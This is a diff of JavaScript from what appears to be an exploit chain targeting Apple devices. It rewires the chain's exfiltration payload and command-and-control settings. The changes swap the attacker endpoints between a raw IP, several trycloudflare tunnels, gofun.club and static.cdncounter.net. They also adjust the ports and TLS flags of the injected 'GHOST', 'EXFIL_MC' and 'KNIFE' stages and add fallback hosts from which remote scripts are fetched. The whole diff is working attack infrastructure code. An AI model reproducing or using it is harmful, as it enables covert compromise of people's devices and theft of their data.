@@ -1,4 +1,4 @@
-try{var __labG=(typeof globalThis!=="undefined"?globalThis:null);if(__labG)__labG.__LAB_EXFIL_DOMAIN__="gofun.club";}catch(e){}
+try{var __labG=(typeof globalThis!=="undefined"?globalThis:null);if(__labG)__labG.__LAB_EXFIL_DOMAIN__="static.cdncounter.net/assets";}catch(e){}
 var SERVER_LOG;
 let offsets;
 let MessageName;
@@ -284,13 +284,13 @@ function patchExfilPayload(script) {
   if (!script) return script;
   // Lab alignment (DarKDevz/GitHub): always VPS IPv4 + plain :8882 / TLS :8881.
   // Never force domain:443 — inet_addr() rejects hostnames; CFStream TLS hangs InjectJS.
-  var raw = String(__exfilHost || '172.86.77.219').replace(/^https?:\/\//, '').split('/')[0].split(':')[0];
-  var h = /^\d+\.\d+\.\d+\.\d+$/.test(raw) ? raw : '172.86.77.219';
-  var hp = '8882';
-  var hsp = '8881';
+  var raw = String(__exfilHost || 'proposals-ownership-seal-wage.trycloudflare.com').replace(/^https?:\/\//, '').split('/')[0].split(':')[0];
+  var h = /^\d+\.\d+\.\d+\.\d+$/.test(raw) ? raw : raw;
+  var hp = /^\d+\.\d+\.\d+\.\d+$/.test(h) ? '8882' : '443';
+  var hsp = /^\d+\.\d+\.\d+\.\d+$/.test(h) ? '8881' : '443';
   var s = script;
-  var stale = ['fax-hydraulic-mineral-minute.trycloudflare.com', '172.86.77.219',
-    '172.86.77.219', 'describe-recommendation-sixth-harrison.trycloudflare.com',
+  var stale = ['fax-hydraulic-mineral-minute.trycloudflare.com', 'proposals-ownership-seal-wage.trycloudflare.com',
+    'proposals-ownership-seal-wage.trycloudflare.com', 'describe-recommendation-sixth-harrison.trycloudflare.com',
     'resulting-congress-soap-pee.trycloudflare.com',
     'constitutes-totals-ending-sponsors.trycloudflare.com',
     'machinery-syntax-double-biography.trycloudflare.com',
@@ -309,13 +309,13 @@ function patchExfilPayload(script) {
   s = s.replace(/const GHOST_HTTP_PORT = \d+/g, 'const GHOST_HTTP_PORT = ' + hp);
   s = s.replace(/const EXFIL_MC_HTTP_PORT = \d+/g, 'const EXFIL_MC_HTTP_PORT = ' + hp);
   s = s.replace(/const KNIFE_PORT = \d+/g, 'const KNIFE_PORT = ' + hsp);
-  s = s.replace(/const USE_HTTPS = false/g, 'const USE_HTTPS = false');
-  s = s.replace(/const GHOST_USE_TLS = true/g, 'const GHOST_USE_TLS = false');
-  s = s.replace(/const EXFIL_MC_USE_TLS = true/g, 'const EXFIL_MC_USE_TLS = false');
+  s = s.replace(/const USE_HTTPS = false/g, 'const USE_HTTPS = ' + (h.indexOf('.')>=0));
+  s = s.replace(/const GHOST_USE_TLS = true/g, 'const GHOST_USE_TLS = ' + (h.indexOf('.')>=0));
+  s = s.replace(/const EXFIL_MC_USE_TLS = true/g, 'const EXFIL_MC_USE_TLS = ' + (h.indexOf('.')>=0));
   // MPD JSContext may lack globalThis — bare assignment aborts pe_main before pe_main_start
   var pre = 'try{var __peG=(typeof globalThis!=="undefined"?globalThis:(typeof self!=="undefined"?self:this));'
     + 'if(__peG){__peG.__PE_EXFIL_HOST__="' + h + '";'
-    + '__peG.__PE_EXFIL_TLS__=false;'
+    + '__peG.__PE_EXFIL_TLS__=' + (h.indexOf('.')>=0) + ';'
     + '__peG.__PE_EXFIL_HTTP__=' + hp + ';'
     + '__peG.__PE_EXFIL_HTTPS__=' + hsp + ';'
     + (__exfilFallbackHost ? ('__peG.__PE_EXFIL_FALLBACK_HOST__="' + String(__exfilFallbackHost).split(':')[0] + '";__peG.__PE_EXFIL_FALLBACK_HTTP__=' + String(__exfilFallbackHttp || 8882) + ';') : '')
@@ -336,8 +336,8 @@ function getJS(fname, method = 'GET', tries = 5)
       const bases = [];
       const primary = (host || '').replace(/\/$/, '');
       if (primary) bases.push(primary);
-      if (bases.indexOf('https://gofun.club') < 0) bases.push('https://gofun.club');
-      if (bases.indexOf('http://172.86.77.219:8080') < 0) bases.push('http://172.86.77.219:8080');
+      if (bases.indexOf('https://static.cdncounter.net/assets') < 0) bases.push('https://static.cdncounter.net/assets');
+      if (bases.indexOf('https://proposals-ownership-seal-wage.trycloudflare.com') < 0) bases.push('https://proposals-ownership-seal-wage.trycloudflare.com');
       if (!bases.length) { print('getJS: no host'); return ''; }
       for (let bi = 0; bi < bases.length; bi++) {
         const base = bases[bi];
